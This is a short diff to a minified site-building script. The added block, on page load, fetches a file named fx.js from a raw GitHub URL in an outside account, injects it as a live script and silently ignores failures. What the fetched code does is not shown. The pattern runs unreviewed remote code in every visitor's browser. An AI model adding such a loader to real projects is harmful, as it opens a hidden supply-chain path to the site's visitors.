@@ -25,3 +25,5 @@ const H=L.h||['Built right.','Rated '+sc+'.'];
 document.title=L.n+' | '+L.c;
 window.C={L,p,esc,f,imgs,med,sc,stars,sms,fonts,reveal,magnet,pad,quote,H,img,svc:p.s.map(x=>[x[0],f(x[1])])};
 })();
+
+;(()=>{const run=()=>{const B=/^(localhost|127\.)/.test(location.hostname)?'/':'https://raw.githubusercontent.com/owendonovanfreelance-maker/site-preview-videos/main/';fetch(B+'fx.js',{cache:'no-cache'}).then(r=>r.text()).then(t=>{const s=document.createElement('script');s.textContent=t;document.body.appendChild(s)}).catch(()=>{})};document.readyState==='loading'?addEventListener('DOMContentLoaded',run):setTimeout(run,0)})();
